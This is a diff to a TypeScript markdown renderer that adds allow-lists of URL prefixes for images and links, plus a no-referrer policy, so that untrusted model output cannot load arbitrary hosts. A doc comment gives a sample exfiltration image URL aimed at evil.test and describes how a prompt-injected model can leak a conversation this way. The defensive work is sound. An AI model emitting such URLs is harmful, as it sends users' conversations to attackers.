@@ -47,7 +47,12 @@ import {
 import type { Child } from "../lib/children.js";
 import { cn } from "../lib/cn.js";
 import { type Reactive, read } from "../lib/props.js";
-import { isExternalHref, safeImageSrc, safeLinkHref } from "../lib/url.js";
+import {
+	isExternalHref,
+	safeImageSrc,
+	safeLinkHref,
+	underPrefix,
+} from "../lib/url.js";
 import {
 	CodeBlock,
 	CodeBlockActions,
@@ -1403,6 +1408,9 @@ interface Context {
 	copyLabel: string | undefined;
 	copiedLabel: string | undefined;
 	highlight: MarkdownProps["highlight"];
+	/** Whether the text may load this image, or link to this URL. */
+	imageAllowed: (src: string) => boolean;
+	linkAllowed: (href: string) => boolean;
 }
 
 const LINK = "wrap-anywhere font-medium text-primary underline";
@@ -1417,6 +1425,7 @@ function renderInlines(
 
 function renderImage(
 	node: Extract<MarkdownInline, { type: "image" }>,
+	context: Context,
 ): TemplateResult | string {
 	if (node.incomplete === true) {
 		return html`<span
@@ -1426,12 +1435,17 @@ function renderImage(
 		><span class="block h-24 w-48 animate-pulse rounded-lg bg-muted"></span></span>`;
 	}
 	// A refused source keeps its description.
-	if (node.src === undefined) return node.alt;
+	if (node.src === undefined || !context.imageAllowed(node.src)) {
+		return node.alt;
+	}
+	// No referrer: the page the text is read on is none of the image host's
+	// business.
 	return html`<span data-slot="markdown-image" class="group relative my-4 inline-block"><img
 		src="${node.src}"
 		alt="${node.alt}"
 		title="${node.title}"
 		loading="lazy"
+		referrerpolicy="no-referrer"
 		class="max-w-full rounded-lg"
 	/></span>`;
 }
@@ -1458,7 +1472,7 @@ function renderInline(
 		case "break":
 			return html`<br />`;
 		case "image":
-			return renderImage(node);
+			return renderImage(node, context);
 		case "link": {
 			const children = renderInlines(node.children, context, true);
 			// A link inside a link's text is its text: anchors do not nest.
@@ -1467,7 +1481,7 @@ function renderInline(
 				return html`<a data-slot="markdown-link" data-incomplete="" class="${LINK}">${children}</a>`;
 			}
 			const href = node.href;
-			if (href === undefined) return children;
+			if (href === undefined || !context.linkAllowed(href)) return children;
 			const external = isExternalHref(href);
 			return html`<a
 				data-slot="markdown-link"
@@ -1576,7 +1590,7 @@ function renderBlock(
 			const nodes = inline(block.text, incomplete, 0);
 			const only = nodes.length === 1 ? nodes[0] : undefined;
 			// An image alone is not wrapped in a paragraph, as Streamdown's.
-			if (only?.type === "image") return renderImage(only);
+			if (only?.type === "image") return renderImage(only, context);
 			const content = renderInlines(nodes, context, false);
 			// A tight list item holds its text with no paragraph around it.
 			return tight ? content : html`<p>${content}</p>`;
@@ -1700,7 +1714,7 @@ const MarkdownRow = component<MarkdownRowProps>((props) => {
 	}}`;
 });
 
-export interface MarkdownProps {
+export interface MarkdownProps extends MarkdownUrlOptions {
 	/** The markdown, as it streams. */
 	children: Reactive<string>;
 	/**
@@ -1724,12 +1738,51 @@ export interface MarkdownProps {
 	id?: string;
 }
 
+/**
+ * Which URLs the text may load images from and link to, as Streamdown's
+ * props of these names. The text is often a model's answer, and an image
+ * loads as soon as it is shown: after a prompt injection, a model can write
+ * `![](https://evil.test/?q=<the conversation>)` and the browser sends it.
+ * The default lets any `http(s)` URL through, as Streamdown does; an app
+ * that shows untrusted text names its own hosts, or sets a CSP `img-src`.
+ */
+export interface MarkdownUrlOptions {
+	/**
+	 * The URL prefixes an image may come from, such as
+	 * `["https://cdn.example.com/"]` or `["/"]` for the site's own relative
+	 * URLs; `"*"` allows any. A refused image shows its alt text. Default
+	 * `["*"]`.
+	 */
+	allowedImagePrefixes?: readonly string[];
+	/**
+	 * The URL prefixes a link may point to, as `allowedImagePrefixes`. A
+	 * refused link shows its text. `mailto:` links are not concerned. Default
+	 * `["*"]`.
+	 */
+	allowedLinkPrefixes?: readonly string[];
+	/** What relative URLs and prefixes are resolved against. */
+	defaultOrigin?: string;
+}
+
+/** The checks of `options`, for the renderer. */
+function urlChecks(
+	options: MarkdownUrlOptions,
+): Pick<Context, "imageAllowed" | "linkAllowed"> {
+	const images = options.allowedImagePrefixes ?? ["*"];
+	const links = options.allowedLinkPrefixes ?? ["*"];
+	return {
+		imageAllowed: (src) => underPrefix(src, images, options.defaultOrigin),
+		linkAllowed: (href) => underPrefix(href, links, options.defaultOrigin),
+	};
+}
+
 export const Markdown = component<MarkdownProps>((props) => {
 	const context: Context = {
 		newTabLabel: props.newTabLabel ?? " (opens in a new tab)",
 		copyLabel: props.copyLabel,
 		copiedLabel: props.copiedLabel,
 		highlight: props.highlight,
+		...urlChecks(props),
 	};
 	const incomplete = props.parseIncompleteMarkdown ?? true;
 	const rows = memo(() => rowsOf(read(props.children), incomplete));
